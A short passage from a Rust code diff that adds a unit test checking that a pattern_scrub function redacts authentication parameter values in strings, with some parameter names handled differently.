+                        let input = format!("x {outer}={inner}={open}SECRET;VALUE12{close}{tail}");
+                        let want = if ["pwd", "token"].contains(&inner) {
+                            input.clone()
+                        } else {
+                            format!("x {outer}={inner}=[REDACTED:auth-param]{tail}")
+                        };
+                        assert_eq!(pattern_scrub(&input), want, "{input}");
+                    }
                 }
             }
         }
